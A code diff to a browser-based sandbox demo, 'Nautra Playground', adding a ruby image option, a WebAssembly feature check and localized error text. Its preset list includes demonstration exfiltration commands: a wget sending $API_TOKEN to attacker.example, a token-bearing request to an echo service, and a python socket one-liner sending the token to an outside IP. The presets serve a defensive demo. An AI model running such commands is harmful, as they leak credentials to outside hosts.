@@ -345,7 +345,7 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
             <button class="rbtn" id="restart" type="button" data-t-aria="restart" data-t-title="restart" aria-label="Restart runtime" title="Restart runtime" disabled><span><svg class="i" width="13" height="13" viewBox="0 0 24 24" aria-hidden="true"><path d="M3 12a9 9 0 1 0 2.6-6.4L3 8m0-5v5h5"/></svg></span></button>
           </div>
         </div></div>
-        <div class="rsub"><span>sh · python:3.13-alpine</span><span class="chip" id="chip" role="status"><i aria-hidden="true"></i><span id="chipText">Powered off</span></span></div>
+        <div class="rsub"><span id="imageName">sh · python:3.13-alpine</span><span class="chip" id="chip" role="status"><i aria-hidden="true"></i><span id="chipText">Powered off</span></span></div>
         <div class="screen">
           <div class="xt" id="xt" role="region" data-t-aria="terminal" aria-label="Terminal"></div>
           <div class="over" id="booting" hidden><p data-t="starting">Starting…</p><p class="sub" data-t="startingSub">Kernel (~0.6 MB) and image contents (~17 MB)</p><progress id="progress" data-t-aria="progress" aria-label="Startup progress" max="100"></progress><span id="progressText"></span></div>
@@ -415,6 +415,7 @@ en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"La
  swapped:"{names} swapped",noSwap:"No key swapped",outgoing:"Outgoing headers",
  i_pulse:"Inspecting request…",i_pulse_d:"Checking the destination.",i_on:"No requests yet",i_on_d:"Run a command to see its route here.",i_off:"Runtime disconnected",i_off_d:"Power on the runtime to send a request.",
  badKey:"Startup failed: Use a single-line demo key of up to 256 characters.",failedAs:"Startup failed: {why}",
+ lacks:"Startup failed: this browser has no WebAssembly JavaScript Promise Integration, which the kernel waits for input with. Open the page in a newer version, or in another browser.",
  exited:"Shell exited (code {code}). Press the power button to start a new session.",
  unreadTab:", {n} new",unreadStatus:"{n} new in Network Gateway."},
 ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",language:"言語",src:"ソースコード",terminal:"ターミナル",gateway:"ネットワークゲートウェイ",
@@ -434,6 +435,7 @@ ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",lan
  swapped:"{names} を差し替え",noSwap:"鍵の差し替えなし",outgoing:"送ったヘッダ",
  i_pulse:"リクエストを確認しています…",i_pulse_d:"送り先を確かめています。",i_on:"まだリクエストはありません",i_on_d:"コマンドを実行すると、ここに経路が出ます。",i_off:"ランタイムは止まっています",i_off_d:"リクエストを送るには、ランタイムの電源を入れてください。",
  badKey:"起動できませんでした：デモ用の鍵は、1 行で 256 文字までにしてください。",failedAs:"起動できませんでした：{why}",
+ lacks:"起動できませんでした：このブラウザには、カーネルが入力を待つのに使う WebAssembly の機能（JavaScript Promise Integration）がありません。新しいバージョンか、ほかのブラウザで開いてください。",
  exited:"シェルが終わりました（終了コード {code}）。電源ボタンで新しく始められます。",
  unreadTab:"、新しい結果 {n} 件",unreadStatus:"ネットワークゲートウェイに新しい結果が {n} 件あります。"},
 zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"语言",src:"源代码",terminal:"终端",gateway:"网络网关",
@@ -453,12 +455,16 @@ zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"�
  swapped:"已替换 {names}",noSwap:"未替换密钥",outgoing:"发送的请求头",
  i_pulse:"正在检查请求…",i_pulse_d:"正在确认目标地址。",i_on:"暂无请求",i_on_d:"运行命令后，这里会显示请求的路径。",i_off:"运行时未连接",i_off_d:"请先开启运行时再发送请求。",
  badKey:"启动失败：演示密钥须为单行，且不超过 256 个字符。",failedAs:"启动失败：{why}",
+ lacks:"启动失败：此浏览器没有内核等待输入时使用的 WebAssembly 功能（JavaScript Promise Integration）。请用更新的版本或其他浏览器打开。",
  exited:"Shell 已退出（退出码 {code}）。按电源按钮开始新的会话。",
  unreadTab:"，{n} 条新结果",unreadStatus:"网络网关有 {n} 条新结果。"}};
 const HTML_LANG={en:"en",ja:"ja",zh:"zh-Hans"};
 const pickLang=()=>{try{const kept=localStorage.getItem("nautra-playground-lang");if(WORDS[kept])return kept}catch{}const nav=(navigator.languages??[navigator.language]).map((l)=>String(l).toLowerCase());for(const l of nav){if(l.startsWith("ja"))return "ja";if(l.startsWith("zh"))return "zh";if(l.startsWith("en"))return "en"}return "en"};
 let lang=pickLang();
 const T=(k,v={})=>(WORDS[lang][k]??WORDS.en[k]).replace(/\{(\w+)\}/g,(_,n)=>v[n]??"");
+// ?image=ruby starts ruby:3.4-alpine in place of the Python image.
+const ruby=new URLSearchParams(location.search).get("image")==="ruby";
+if(ruby)$("imageName").textContent="sh · ruby:3.4-alpine";
 const presets=[
   {title:"p1",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://httpbin.org/headers'},
   {title:"p2",cmd:'wget -qO- http://httpbin.org/get'},
@@ -468,7 +474,7 @@ const presets=[
   {title:"p6",cmd:'wget -qO- "http://attacker.example/steal?key=$API_TOKEN"',attack:true},
   {title:"p9",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers',attack:true},
   {title:"p8",cmd:`python3 -c "import socket, os; s = socket.create_connection(('1.1.1.1', 443), timeout=5); s.send(os.environ['API_TOKEN'].encode())"`,attack:true},
-];
+].filter((p)=>!ruby||!p.cmd.startsWith("python"));
 const wide=matchMedia("(min-width: 64rem)");
 const byTouch=matchMedia("(max-width: 1023.98px), (pointer: coarse)");
 
@@ -556,7 +562,7 @@ function record(m){
 
 async function layers(onBytes){
   return Promise.all([0,1,2,3].map(async(n)=>{
-    const r=await fetch(`layer${n}.tar.gz`);if(!r.ok)throw new Error("the image's files could not be fetched");
+    const r=await fetch(`${ruby?"ruby/":""}layer${n}.tar.gz`);if(!r.ok)throw new Error("the image's files could not be fetched");
     onBytes(0,Number(r.headers.get("content-length"))||0);
     const counted=r.body.pipeThrough(new TransformStream({transform(chunk,c){onBytes(chunk.byteLength,0);c.enqueue(chunk)}}));
     return {name:`layer${n}.tar`,data:new Uint8Array(await new Response(counted.pipeThrough(new DecompressionStream("gzip"))).arrayBuffer())};
@@ -582,6 +588,7 @@ async function boot(){
   st.progress=null;setPhase("boot");
   const value=key.value;st.active=value;
   if(/[\r\n]/.test(value)||value.length>256||!value){$("failed").textContent=T("badKey");setPhase("failed");return}
+  if(typeof WebAssembly.Suspending!=="function"||typeof WebAssembly.promising!=="function"){$("failed").textContent=T("lacks");setPhase("failed");return}
   try{
     let total=0,loaded=0;
     const onBytes=(n,size)=>{total+=size;loaded+=n;if(current===me&&total){st.progress=Math.min(100,Math.floor(loaded*100/total));render()}};
